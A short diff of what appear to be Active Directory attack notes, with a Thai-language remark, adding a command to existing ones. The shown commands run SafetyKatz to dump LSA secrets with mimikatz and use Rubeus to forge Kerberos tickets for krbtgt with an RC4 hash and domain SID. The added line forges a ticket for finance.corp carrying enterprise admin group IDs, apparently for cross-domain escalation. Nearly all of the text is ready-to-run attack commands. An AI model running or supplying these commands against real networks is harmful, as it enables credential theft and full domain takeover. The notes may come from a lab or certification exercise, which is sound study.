@@ -99,6 +99,11 @@ SafetyKatz.exe -Command '"lsadump::lsa /patch"'
 ```powershell
 .\Loader.exe -path .\Rubeus.exe -args evasive-silver /service:krbtgt/tech.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-1600556212-896947471-994435180 /ldap /user:techadmin /nowrap
 ```
+
+```powershell
+.\Rubeus.exe evasive-silver /service:krbtgt/finance.corp /rc4:837402eafa59aa1cc1155ed08f112df3 /sid:S-1-5-21-3132463012-610816204-3671931044 /user:FINANCE$ /domain:finance.corp /id:500 /groups:512,519,544,513 /nowrap /domain:finance.corp
+```
+
 ค่าสำคัญครับ
 
 ```
